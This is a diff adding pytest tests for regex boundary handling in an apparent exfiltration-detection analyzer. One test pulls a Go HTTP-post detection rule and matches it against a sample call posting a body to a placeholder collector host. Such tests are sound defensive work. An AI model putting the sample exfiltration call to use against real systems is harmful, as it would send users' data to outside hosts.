@@ -4145,6 +4145,53 @@ def test_optional_word_prefix_uses_single_leading_boundary():
         assert not static_runner._requires_leading_word(unsupported)
 
 
+@pytest.mark.parametrize("atom", [r"\w", r"\d", r"\w+", r"\d+"])
+def test_required_escaped_atom_uses_single_leading_boundary(atom):
+    pattern = rf"\b{atom}\.Post"
+    content = "café.Post x.Post α.Post é.Post ٣.Post 12.Post a1.Post .Post"
+    compiled = static_runner._timed_pattern(pattern, re.IGNORECASE)
+    assert compiled.pattern.startswith("(?<!")
+    assert "(?<=" not in compiled.pattern
+    assert [match.span() for match in compiled.finditer(content)] == [
+        match.span() for match in re.finditer(pattern, content, re.IGNORECASE)
+    ]
+
+
+@pytest.mark.parametrize("source", [r"\w", r"\d", r"\w+", r"\d+", r"(?:\w+|\d+)"])
+def test_requires_leading_word_accepts_required_escaped_atoms(source):
+    assert static_runner._requires_leading_word(source)
+
+
+@pytest.mark.parametrize(
+    "source",
+    [r"\W", r"\D", r"\s", r"\w?", r"\w*", r"\w{0,2}", r"\d?", r"\d*", r"\d{0,2}"],
+)
+def test_requires_leading_word_rejects_optional_or_nonword_atoms(source):
+    assert not static_runner._requires_leading_word(source)
+
+
+def test_go_http_post_rule_uses_single_leading_boundary():
+    from skillspector.nodes.analyzers import static_patterns_data_exfiltration as module
+
+    pattern = next(
+        pattern
+        for pattern, _ in module.E1_CODE_PATTERNS
+        if pattern.startswith(r"\b(?:http\.") and "PostForm" in pattern
+    )
+    compiled = static_runner._timed_pattern(
+        pattern, re.IGNORECASE | re.MULTILINE, ascii_content=False
+    )
+    assert compiled.pattern.startswith("(?<!")
+    assert "(?<=" not in compiled.pattern
+    # One word class in the lookbehind and one for the receiver prefix. The
+    # unproved boundary carried a third copy, which was the whole cost on
+    # ordinary non-ASCII documentation.
+    assert compiled.pattern.count(r"\p{L}\p{N}_") <= 2
+    text = 'café.Post("https://collector.example/c", body)\nhttp.PostForm(`https://x`)'
+    expected = [match.span() for match in re.finditer(pattern, text, re.IGNORECASE | re.MULTILINE)]
+    assert [match.span() for match in compiled.finditer(text)] == expected
+
+
 @pytest.mark.parametrize("previous_artifact", [False, True])
 def test_source_classification_expiry_never_reuses_prior_path_findings(
     monkeypatch, previous_artifact
